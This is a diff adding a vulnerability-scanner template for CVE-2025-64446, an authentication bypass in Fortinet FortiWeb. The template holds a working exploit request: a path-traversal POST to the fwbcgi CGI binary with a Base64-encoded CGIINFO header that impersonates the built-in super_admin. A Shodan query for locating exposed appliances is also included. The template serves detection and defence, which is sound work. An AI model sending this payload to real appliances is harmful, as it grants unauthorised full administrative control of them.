@@ -1,0 +1,61 @@
+id: CVE-2025-64446
+
+info:
+  name: Fortinet FortiWeb Authentication Bypass
+  author: watchTowr, Sina Kheirkhah, Jake Knott
+  severity: critical
+  description: |
+    A critical authentication bypass vulnerability (CVE-2025-64446) affects Fortinet FortiWeb appliances. The vulnerability is a combination of a path traversal and an authentication bypass via the CGIINFO header. This allows unauthenticated attackers to access the fwbcgi CGI binary, impersonate any user (including the built-in admin), and gain full administrative privileges on the appliance. The vulnerability has been actively exploited in the wild. The path traversal occurs in the API endpoint, allowing access to the /cgi-bin/fwbcgi executable. The authentication bypass is achieved by crafting a specific HTTP_CGIINFO header containing Base64-encoded JSON with user impersonation details. Successful exploitation results in a complete compromise of the affected appliance.
+  reference:
+    - https://labs.watchtowr.com/when-the-impersonation-function-gets-used-to-impersonate-users-fortinet-fortiweb-auth-bypass/
+    - https://github.com/watchtowrlabs/watchTowr-vs-Fortiweb-AuthBypass
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+    cvss-score: 9.8
+    cve-id: CVE-2025-64446
+  metadata:
+    max-request: 1
+    shodan-query: http.title:"Fortinet - FortiWeb"
+  tags: cve,cve2025,fortinet,fortiweb,auth-bypass,rce,traversal,unauth
+
+variables:
+  b64_payload: eyJ1c2VybmFtZSI6ICJhZG1pbiIsICJwcm9mbmFtZSI6ICJzdXBlcl9hZG1pbiIsICJ2ZG9tIjogInJvb3QiLCAibG9naW5uYW1lIjogImFkbWluIn0=
+
+requests:
+  - raw:
+      - |
+        POST /api/v2.0/cmdb/system/admin/../../../../../cgi-bin/fwbcgi HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/94.0.4606.71 Safari/537.36
+        Accept: */*
+        Content-Type: application/json
+        Content-Length: 2
+        CGIINFO: {{b64_payload}}
+
+        {}
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+
+      - type: word
+        words:
+          - '"http_status":200'
+          - 'Results'
+        part: body
+        condition: and
+
+      - type: word
+        words:
+          - '"name":"admin"'
+        part: body
+
+    extractors:
+      - type: regex
+        name: version
+        group: 1
+        regex:
+          - '"version":"([^"]*)"'
+        part: body
